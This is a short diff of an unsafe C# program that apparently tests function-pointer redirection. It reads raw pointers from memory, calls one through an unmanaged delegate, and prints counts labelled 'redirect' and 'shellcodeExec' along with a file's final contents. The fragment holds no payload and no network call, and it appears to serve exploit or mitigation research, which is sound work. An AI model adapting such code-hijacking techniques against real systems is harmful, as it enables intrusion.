@@ -550,11 +550,13 @@ static unsafe class Program
             ulong raw2 = System.Threading.Volatile.Read(ref *(ulong*)((byte*)hp2 + 48));
             if (raw2 == safeAddr)
             {
-                try { if (File.Exists(path)) File.Delete(path); } catch { }
                 int r2 = ((delegate* unmanaged<int>)raw2)();
-                if (!File.Exists(path) && r2 == (Arm64 ? 1 : 7)) control++;
+                if (r2 == (Arm64 ? 1 : 7)) control++;
             }
         }
+        bool finalExists = false; string finalContent = "";
+        try { finalExists = File.Exists(path); if (finalExists) finalContent = File.ReadAllText(path).Trim(); } catch { }
+        Console.WriteLine($"ZEROFN|final|exists={finalExists}|path={path}|content={finalContent}");
         Console.WriteLine($"ZEROFN|variant={variant}|arch={RuntimeInformation.ProcessArchitecture}|redirect={redirected}/{trials}|shellcodeExec={exec}/{trials}|control={control}/{trials}");
     }
 
